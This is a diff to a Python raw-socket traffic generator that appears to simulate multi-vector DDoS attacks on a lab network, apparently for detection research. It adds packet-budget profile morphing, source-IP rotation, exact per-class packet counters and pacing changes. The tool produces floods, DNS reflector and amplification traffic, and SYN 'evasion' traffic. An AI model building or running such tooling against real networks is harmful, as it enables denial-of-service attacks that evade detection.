@@ -24,6 +24,7 @@ import hashlib
 import json
 import os
 from pathlib import Path
+import queue
 import random
 import secrets
 import socket
@@ -470,6 +471,8 @@ def build_raw_bank(rng, src_mac_b, dst_mac_b, profile, *, pool_size=4096, batch=
     return {
         "frames": frames_out,
         "bufs": bufs,
+        "frame_classes": chosen,
+        "frame_lens": [len(p) for p in frames_out],
         "iovs": iovs,
         "batches": batches,
         "n_batches": n_batches,
@@ -512,23 +515,27 @@ def _dns_worker(stop_ev, state_lock, state_ref, reflectors, seed, token, stats_o
         q_bytes = 0
         next_due = float(time.monotonic_ns())
         while not stop_ev.is_set():
-            with state_lock:
-                prof = state_ref["profile"]
+            prof = state_ref["snapshot"][0]
             k_refl = min(len(reflectors), prof["dns_reflector_count"])
             active_refs = rng.sample(reflectors, k_refl)
             pps = max(1, int(prof["dns_pps"]))
             jitter = float(prof["dns_jitter_ratio"])
             base_gap_ns = 1_000_000_000.0 / pps
-            gap_ns = max(1000.0, base_gap_ns * rng.uniform(max(0.05, 1.0 - jitter), 1.0 + jitter))
+            lo_m = max(0.05, 1.0 - jitter)
+            hi_m = 2.0 - lo_m
+            gap_ns = max(1000.0, base_gap_ns * rng.uniform(lo_m, hi_m))
             now = time.monotonic_ns()
             rem = next_due - now
             if rem > 1_000_000:
                 stop_ev.wait(min(0.05, (rem - 500_000) / 1e9))
                 if stop_ev.is_set():
                     break
-            while time.monotonic_ns() < next_due and not stop_ev.is_set():
-                pass
-            next_due = max(float(time.monotonic_ns()), next_due + gap_ns)
+            elif rem > 50_000 and not stop_ev.is_set():
+                stop_ev.wait((rem - 20_000) / 1e9)
+                if stop_ev.is_set():
+                    break
+            floor_due = float(time.monotonic_ns()) - 50_000_000.0
+            next_due = max(floor_due, next_due + gap_ns)
 
             idx, _, smac_b, dmac_b, rip = rng.choice(active_refs)
             frame = build_dns_query_frame(rng, smac_b, dmac_b, rip, token, prof, dst_ip=dst_ip)
@@ -601,8 +608,12 @@ def run_multi_attack(args):
         dst_ip=dst_ip, include_dns_direct=use_dns_direct,
     )
 
+    morph_mode = args.morph_mode
+    if morph_mode == "auto":
+        morph_mode = "packets" if args.pps > 0 else "wall"
+
     state_lock = threading.Lock()
-    state_ref = {"profile": cur_profile, "bank": active_bank}
+    state_ref = {"snapshot": (cur_profile, active_bank)}
     stop_ev = threading.Event()
     epoch_history = [_epoch_summary_record(cur_profile, active_bank, "init", 0.0)]
     print(json.dumps({"seed": run_seed, **epoch_history[0]}), flush=True)
@@ -618,7 +629,57 @@ def run_multi_attack(args):
         )
         dns_thread.start()
 
+    transition_q = queue.Queue(maxsize=2) if morph_mode == "packets" else None
+
     def _morph_worker():
+        if morph_mode == "packets":
+            epoch_idx = 0
+            prof = cur_profile
+            next_morph_pkt = max(1, int(round(prof["duration_s"] * args.pps)))
+            next_rot_pkt = max(1, int(round(prof["ip_rotate_s"] * args.pps)))
+            total_budget = int(round(args.seconds * args.pps)) + args.batch * 2
+            while not stop_ev.is_set():
+                threshold = min(next_morph_pkt, next_rot_pkt)
+                if threshold > total_budget:
+                    break
+                if threshold == next_morph_pkt:
+                    epoch_idx += 1
+                    prof = sample_morph_profile(
+                        morph_rng, ip_pool,
+                        morph_min_s=args.morph_min_s, morph_max_s=args.morph_max_s,
+                        ip_rot_min_s=args.ip_rot_min_s, ip_rot_max_s=args.ip_rot_max_s,
+                        epoch_idx=epoch_idx, include_dns_direct=use_dns_direct,
+                        include_evasion=args.include_evasion,
+                    )
+                    new_bank = build_raw_bank(
+                        morph_rng, src_mac_b, dst_mac_b, prof,
+                        pool_size=args.pool_size, batch=args.batch,
+                        dst_ip=dst_ip, include_dns_direct=use_dns_direct,
+                    )
+                    next_morph_pkt = threshold + max(1, int(round(prof["duration_s"] * args.pps)))
+                    next_rot_pkt = threshold + max(1, int(round(prof["ip_rotate_s"] * args.pps)))
+                    ev_name = "morph"
+                else:
+                    prof = rotate_profile_ips(
+                        morph_rng, prof, ip_pool,
+                        ip_rot_min_s=args.ip_rot_min_s, ip_rot_max_s=args.ip_rot_max_s,
+                    )
+                    new_bank = build_raw_bank(
+                        morph_rng, src_mac_b, dst_mac_b, prof,
+                        pool_size=args.pool_size, batch=args.batch,
+                        dst_ip=dst_ip, include_dns_direct=use_dns_direct,
+                    )
+                    next_rot_pkt = threshold + max(1, int(round(prof["ip_rotate_s"] * args.pps)))
+                    ev_name = "ip_rotate"
+                item = (threshold, ev_name, prof, new_bank)
+                while not stop_ev.is_set():
+                    try:
+                        transition_q.put(item, timeout=0.05)
+                        break
+                    except queue.Full:
+                        continue
+            return
+
         t0 = time.monotonic()
         epoch_idx = 0
         prof = cur_profile
@@ -660,10 +721,10 @@ def run_multi_attack(args):
                 )
                 next_ip_rot = now + prof["ip_rotate_s"]
                 ev_name = "ip_rotate"
+            # Atomic reference swap keeps TX hot path lock-free.
+            state_ref["snapshot"] = (prof, new_bank)
+            rec = _epoch_summary_record(prof, new_bank, ev_name, elapsed)
             with state_lock:
-                state_ref["profile"] = prof
-                state_ref["bank"] = new_bank
-                rec = _epoch_summary_record(prof, new_bank, ev_name, elapsed)
                 epoch_history.append(rec)
             print(json.dumps(rec), flush=True)
 
@@ -676,45 +737,79 @@ def run_multi_attack(args):
     fd = sock.fileno()
 
     sent_raw = 0
+    sent_l2_bytes = 0
     errors_raw = 0
     raw_class_approx = {c: 0.0 for c in ALL_FIVE_CLASSES}
+    raw_class_exact = {c: {"packets": 0, "l2_bytes": 0} for c in ALL_FIVE_CLASSES}
     raw_evasion_approx = 0.0
     host_before = node1_gen.read_host_metrics()
     t_start = time.monotonic_ns()
     t_end = t_start + int(args.seconds * 1_000_000_000)
     next_due = float(t_start)
+    next_trans = None
 
     try:
         while True:
             now = time.monotonic_ns()
             if now >= t_end:
                 break
-            with state_lock:
-                bank = state_ref["bank"]
-                prof = state_ref["profile"]
+            if transition_q is not None:
+                if next_trans is None:
+                    try:
+                        next_trans = transition_q.get_nowait()
+                    except queue.Empty:
+                        next_trans = None
+                while next_trans is not None and sent_raw >= next_trans[0]:
+                    _, ev_name, new_prof, new_bank = next_trans
+                    state_ref["snapshot"] = (new_prof, new_bank)
+                    rec = _epoch_summary_record(new_prof, new_bank, ev_name, round((now - t_start) / 1e9, 3))
+                    with state_lock:
+                        epoch_history.append(rec)
+                    print(json.dumps(rec), flush=True)
+                    try:
+                        next_trans = transition_q.get_nowait()
+                    except queue.Empty:
+                        next_trans = None
 
+            prof, bank = state_ref["snapshot"]
             bmax = min(bank["batch"], prof["batch_max"])
             bmin = min(bmax, prof["batch_min"])
+            send_cnt = bmax if args.fixed_batch else tx_rng.randint(bmin, bmax)
             if args.pps > 0:
-                send_cnt = tx_rng.randint(bmin, bmax)
-                jitter = prof["jitter_ratio"]
-                interval_ns = (send_cnt * 1_000_000_000.0 / args.pps) * tx_rng.uniform(
-                    max(0.05, 1.0 - jitter), 1.0 + jitter
-                )
                 rem = next_due - now
-                if rem > 1_500_000:
-                    time.sleep((rem - 1_000_000) / 1e9)
+                if rem > 250_000:
+                    time.sleep((rem - 150_000) / 1e9)
                 while time.monotonic_ns() < next_due:
                     pass
-                next_due = max(float(time.monotonic_ns()), next_due + interval_ns)
-            else:
-                send_cnt = bank["batch"] if args.fixed_batch else tx_rng.randint(bmin, bmax)
 
             # Random batch selection breaks sequential ring repetition inside each active bank
-            b = bank["batches"][tx_rng.randrange(bank["n_batches"])]
+            bidx = tx_rng.randrange(bank["n_batches"])
+            b = bank["batches"][bidx]
             rc = _LIBC.sendmmsg(fd, b, send_cnt, 0)
+            if args.pps > 0:
+                actual_cnt = rc if rc > 0 else 1
+                if args.no_jitter:
+                    jit_mult = 1.0
+                else:
+                    jitter = prof["jitter_ratio"]
+                    lo_m = max(0.05, 1.0 - jitter)
+                    hi_m = 2.0 - lo_m
+                    jit_mult = tx_rng.uniform(lo_m, hi_m)
+                interval_ns = (actual_cnt * 1_000_000_000.0 / args.pps) * jit_mult
+                # Preserve bounded pacing credit (up to 50 ms) to avoid systematic rate under-delivery.
+                floor_due = float(time.monotonic_ns()) - 50_000_000.0
+                next_due = max(floor_due, next_due + interval_ns)
             if rc > 0:
                 sent_raw += rc
+                base = bidx * bank["batch"]
+                classes_arr = bank["frame_classes"]
+                lens_arr = bank["frame_lens"]
+                for k in range(rc):
+                    c_sent = classes_arr[base + k]
+                    flen = lens_arr[base + k]
+                    raw_class_exact[c_sent]["packets"] += 1
+                    raw_class_exact[c_sent]["l2_bytes"] += flen
+                    sent_l2_bytes += flen
                 for cname, w in prof["class_weights"].items():
                     raw_class_approx[cname] = raw_class_approx.get(cname, 0.0) + rc * w
                 raw_evasion_approx += rc * bank["evasion_syn_frac"]
@@ -734,6 +829,7 @@ def run_multi_attack(args):
     report = {
         "mode": "multi_attack_adaptive_random",
         "seed": run_seed,
+        "morph_mode": morph_mode,
         "iface": args.iface,
         "dst_mac": args.dst_mac,
         "dst_ip": dst_ip,
@@ -742,9 +838,11 @@ def run_multi_attack(args):
         "target_pps": args.pps,
         "duration_s": round(elapsed_s, 4),
         "raw_tx_packets": sent_raw,
+        "raw_l2_bytes_total": sent_l2_bytes,
         "raw_send_errors": errors_raw,
         "raw_achieved_pps": round(sent_raw / elapsed_s, 1),
         "raw_class_counts_approx": {k: int(round(v)) for k, v in raw_class_approx.items() if v > 0},
+        "raw_class_exact": raw_class_exact,
         "raw_evasion_syn_approx": int(round(raw_evasion_approx)),
         "dns": dns_stats,
         "morph_epochs": sum(1 for e in hist_snap if e["event"] in ("init", "morph")),
@@ -784,7 +882,10 @@ def build_parser():
     p.add_argument("--ip-rot-max-s", type=float, default=1.8, help="Max seconds between random source-IP rotations")
     p.add_argument("--pool-size", type=int, default=4096, help="Prebuilt frame bank size (multiple of --batch)")
     p.add_argument("--batch", type=int, default=64, help="Max sendmmsg batch size (1..64)")
-    p.add_argument("--fixed-batch", action="store_true", help="Keep constant batch=64 in wire-max mode for peak throughput")
+    p.add_argument("--fixed-batch", action="store_true", help="Keep constant batch size in paced and wire-max modes")
+    p.add_argument("--morph-mode", choices=("auto", "packets", "wall"), default="auto",
+                   help="Trigger morph/IP-rotation by deterministic packet budget (auto when --pps > 0) or wall clock")
+    p.add_argument("--no-jitter", action="store_true", help="Disable inter-batch timing jitter in paced mode")
     p.add_argument("--ip-pool", default=None, help="Optional comma-separated subset of 192.168.10.x safe lab IPs")
     p.add_argument("--no-dns", action="store_true", help="Disable concurrent ddr*h DNS reflector queries")
     p.add_argument("--dns-direct", action="store_true", help="Send direct randomized DNS amplification responses (QR=1, sport=53) inside raw bank")
